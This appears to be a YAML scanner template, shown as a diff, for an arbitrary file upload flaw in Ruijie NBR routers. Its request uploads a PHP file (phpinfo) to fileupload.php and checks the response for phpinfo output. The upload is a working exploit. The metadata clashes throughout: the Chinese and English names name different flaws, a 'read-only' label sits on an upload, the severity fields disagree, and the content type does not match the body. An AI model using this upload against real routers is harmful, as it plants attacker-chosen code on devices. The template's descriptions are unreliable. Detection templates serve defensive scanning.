@@ -1,0 +1,84 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2937
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /ddi/server/fileupload.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      --00content0boundary00
+      Content-Disposition: form-data; name="uploadDir"
+
+      upload
+      --00content0boundary00
+      Content-Disposition: form-data; name="file"; filename="1.php"
+
+      <?php phpinfo();?>
+      --00content0boundary00--
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - ruijie
+Tags:
+  - upload
+  - dos
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 锐捷NBR路由器fileupload.php任意文件上传漏洞
+    Description: |-
+      锐捷NBR路由器是锐捷网络科技有限公司推出的一款高性能企业级路由器。NBR是"Next-Generation Broadband Router"的缩写，意为"下一代宽带路由器"。该路由器具有强大的处理能力和丰富的功能，适用于中小型企业、校园网络和数据中心等场景。锐捷 NBR 路由器 存在任意文件上传漏洞，可能导致执行恶意代码、服务器拒绝服务、数据泄露、网站篡改和横向渗透等危害。
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: app.name=="Ruijie 锐捷 EWEB" - 登录页面
+  en:
+    Name: Ruijie phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: Ruijie
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/lskqezuqwwkwqg5i
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
